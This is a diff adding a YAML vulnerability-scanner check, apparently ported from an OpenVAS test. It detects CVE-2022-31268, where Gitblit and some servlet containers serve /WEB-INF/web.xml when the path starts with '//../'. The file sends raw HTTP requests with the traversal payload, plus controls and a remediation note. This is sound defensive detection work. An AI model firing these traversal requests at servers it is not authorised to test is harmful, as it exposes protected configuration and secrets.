@@ -1,0 +1,205 @@
+# '/../WEB-INF/' deployment-descriptor disclosure via a "//../" prefix (CVE-2022-31268)
+#
+# Gitblit 1.9.3 and other servlet containers / front-end web servers check the request
+# path against "/WEB-INF/" before collapsing "//../", so "//../WEB-INF/web.xml" (also under
+# the "/resources" context, and in lower case on case-insensitive file systems) serves the
+# web application's deployment descriptor.
+#
+# Detection (QoD 75 — read-only proof that the protected file is served):
+#   for each base ("" and /resources):
+#   1. GET <base>/WEB-INF/web.xml — already readable means a plain exposure, not this
+#      bypass: nothing is reported for that base;
+#   2. GET <base>//../WEB-INF/web.xml, then <base>//../web-inf/web.xml: hit = HTTP 200 AND
+#      an opening descriptor element at the start of a line (<web-app ...>, <servlet>,
+#      <servlet-mapping>) and a closing one at the end of a line (the NASL's base + extra
+#      patterns, tolerant of CRLF, namespace prefixes and trailing blanks);
+#   3. control (fail-closed): the same variant naming an absent file
+#      (web.xml.noctis-absent-<token>) must NOT return a descriptor and must be answered
+#      at all — a blanket responder / honeypot is not reported.
+#
+# Better than the OpenVAS NASL: requires HTTP 200 (the NASL matches the body only, so an
+# error page quoting XML can match), adds the absent-file control, sends "//../" verbatim
+# over a raw socket (an HTTP client normalises it before sending), and quotes only the
+# name of the descriptor's root element in the evidence (web.xml can hold secrets), where
+# the NASL pastes 1500 bytes of it.
+#
+# Ported from OpenVAS/Greenbone NVT `2022/gb_web-inf_slashdotdot_info_disclosure.nasl`
+# (OID 1.3.6.1.4.1.25623.1.0.104266, GPL-2.0-only).
+uid: 5b0c1d9e-3f7a-4e2b-9a64-8d1c7e52f0a3
+name: "'/../WEB-INF/' Deployment Descriptor Disclosure (HTTP)"
+description: |
+  Detects servlet containers and web servers (Gitblit 1.9.3 and earlier among them) that
+  serve the protected /WEB-INF/web.xml deployment descriptor of a Java web application when
+  the path is written with a "//../" prefix, at the web root or under the /resources context.
+  The test first checks that the plain /WEB-INF/web.xml is not readable, then requests
+  //../WEB-INF/web.xml and //../web-inf/web.xml verbatim and reports a finding when the
+  reply is HTTP 200 and contains a real descriptor (an opening and a closing <web-app>,
+  <servlet> or <servlet-mapping> element). A control request for a file name that cannot
+  exist must not return a descriptor, so servers that answer every such URL with the same
+  content are not reported. Only the name of the descriptor's root element is quoted in the
+  evidence, never its content.
+cves: [CVE-2022-31268]
+cvss: 7.5
+severity: high
+category: exposure
+confidence_base: 0.25
+tags: [web-inf, web-xml, servlet, java, gitblit, information-disclosure]
+services: [http, https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2022-31268"
+
+steps:
+  # Pre-initialise every stored result: a refused / reset connection leaves store_as unset.
+  - id: init-plain-r
+    action: set_var
+    var_name: plain_r
+    var_value: {connected: false, banner: ""}
+  - id: init-up-r
+    action: set_var
+    var_name: up_r
+    var_value: {connected: false, banner: ""}
+  - id: init-upc-r
+    action: set_var
+    var_name: upc_r
+    var_value: {connected: false, banner: ""}
+  - id: init-lo-r
+    action: set_var
+    var_name: lo_r
+    var_value: {connected: false, banner: ""}
+  - id: init-loc-r
+    action: set_var
+    var_name: loc_r
+    var_value: {connected: false, banner: ""}
+  - id: init-plain-g
+    action: set_var
+    var_name: plain_g
+    var_value: {connected: false, banner: ""}
+  - id: init-up-g
+    action: set_var
+    var_name: up_g
+    var_value: {connected: false, banner: ""}
+  - id: init-upc-g
+    action: set_var
+    var_name: upc_g
+    var_value: {connected: false, banner: ""}
+  - id: init-lo-g
+    action: set_var
+    var_name: lo_g
+    var_value: {connected: false, banner: ""}
+  - id: init-loc-g
+    action: set_var
+    var_name: loc_g
+    var_value: {connected: false, banner: ""}
+
+  - id: plain-r
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /WEB-INF/web.xml HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: plain_r
+  - id: up-r
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET //../WEB-INF/web.xml HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: up_r
+  - id: upc-r
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET //../WEB-INF/web.xml.noctis-absent-{{oob_token}} HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: upc_r
+  - id: lo-r
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET //../web-inf/web.xml HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: lo_r
+  - id: loc-r
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET //../web-inf/web.xml.noctis-absent-{{oob_token}} HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: loc_r
+  - id: plain-g
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /resources/WEB-INF/web.xml HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: plain_g
+  - id: up-g
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /resources//../WEB-INF/web.xml HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: up_g
+  - id: upc-g
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /resources//../WEB-INF/web.xml.noctis-absent-{{oob_token}} HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: upc_g
+  - id: lo-g
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /resources//../web-inf/web.xml HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: lo_g
+  - id: loc-g
+    action: tcp_connect
+    port: "{{port}}"
+    send: "GET /resources//../web-inf/web.xml.noctis-absent-{{oob_token}} HTTP/1.0\r\nHost: {{target_host}}\r\nUser-Agent: noctis\r\nConnection: close\r\n\r\n"
+    timeout_secs: 10
+    store_as: loc_g
+
+  - id: verdict
+    action: script
+    store_as: webinf
+    code: |
+      let ok = "^HTTP/1\\.[01] 200";
+      let open = "^\\s*(?:<\\?xml[^>]*\\?>\\s*)?<(?:[A-Za-z][A-Za-z0-9_.-]*:)?(web-app|servlet|servlet-mapping)([ \\t>]|\\s*$)";
+      let close = "^\\s*</(?:[A-Za-z][A-Za-z0-9_.-]*:)?(web-app|servlet|servlet-mapping)>\\s*$";
+      let res = #{ hit: false, url: "", root: "" };
+      let sets = [
+        ["", plain_r.banner, up_r.banner, upc_r.banner, lo_r.banner, loc_r.banner],
+        ["/resources", plain_g.banner, up_g.banner, upc_g.banner, lo_g.banner, loc_g.banner]
+      ];
+      for s in sets {
+        let pre = s[0];
+        let pb = if type_of(s[1]) == "string" { s[1] } else { "" };
+        // Plain /WEB-INF/web.xml already readable: plain exposure, not this bypass.
+        if ereg(ok, pb) && egrep(open, pb) != "" && egrep(close, pb) != "" { continue; }
+        let tries = [[s[2], s[3], "//../WEB-INF/web.xml"], [s[4], s[5], "//../web-inf/web.xml"]];
+        for t in tries {
+          let b = if type_of(t[0]) == "string" { t[0] } else { "" };
+          let c = if type_of(t[1]) == "string" { t[1] } else { "" };
+          // Fail-closed: the control must have been answered and carry no descriptor.
+          if c == "" { continue; }
+          if ereg(ok, c) && egrep(open, c) != "" && egrep(close, c) != "" { continue; }
+          let o = egrep(open, b);
+          if ereg(ok, b) && o != "" && egrep(close, b) != "" {
+            res.hit = true;
+            res.url = pre + t[2];
+            res.root = eregmatch(open, split(o, "\n")[0])[1];
+            break;
+          }
+        }
+        if res.hit { break; }
+      }
+      res
+
+  - id: report
+    action: match
+    source: webinf.hit
+    pattern: "^true$"
+    condition: "webinf.hit == true"
+    on_match:
+      stop: true
+      finding:
+        confidence_delta: 0.50
+        qod: 75
+        title: "WEB-INF/web.xml Deployment Descriptor Disclosure via '//../' path"
+        evidence: "GET {{webinf.url}} returned HTTP 200 with the web application's deployment descriptor (root element <{{webinf.root}}>) while the plain /WEB-INF/web.xml was not readable; a control request for an absent file under the same path did not return one."
+        remediation: "Upgrade the product (Gitblit: 1.9.4 or later) or the servlet container so the request path is normalised before the /WEB-INF/ access check, or deny every request under /WEB-INF/ and /META-INF/ in a front-end web server in a case-insensitive way."
